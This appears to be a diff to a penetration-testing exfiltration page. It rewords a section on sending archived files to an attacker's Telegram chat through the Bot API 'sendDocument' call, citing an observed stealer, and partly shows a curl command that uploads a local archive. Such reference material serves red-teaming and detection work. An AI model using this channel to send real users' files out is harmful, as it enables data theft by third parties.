@@ -294,9 +294,9 @@ Notes:
 
 ## Telegram Bot API file upload
 
-An observed stealer archived collected data and sent it to an attacker-controlled Telegram chat with the Bot API's `sendDocument` method over HTTPS.<sup>[[16]](#references)[[17]](#references)</sup>
+Staged files can be archived and sent over HTTPS to a Telegram chat with the Bot API's `sendDocument` method. The cited case used this channel for archive exfiltration.<sup>[[16]](#references)[[17]](#references)</sup>
 
-Unlike a write-only webhook, `sendDocument` needs a valid bot token and reachable `chat_id`, accepts a local archive in the multipart/form-data `document` field, currently limits uploads to 50 MB on the hosted API, and reports success in its JSON `ok` field.<sup>[[18]](#references)</sup>
+The sender needs a valid bot token and a destination chat where the bot can post. Supply the chat as `chat_id` and the local archive as the multipart/form-data `document` field. The hosted API currently limits documents to 50 MB; check the JSON `ok` field to distinguish success from an API error.<sup>[[18]](#references)</sup>
 
 ```bash
 curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
@@ -688,5 +688,3 @@ Then copy-paste the text into the windows-shell and a file called nc.exe will be
 - [16] [Virus Bulletin - Gorbag: Orcs at the border (white paper)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
 - [17] [ESET Research - Gorbag: Orcs at the border harvesting intelligence from Ukraine](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
 - [18] [Telegram Bot API - sendDocument](https://core.telegram.org/bots/api#senddocument)
-
-{{#include ../banners/hacktricks-training.md}}
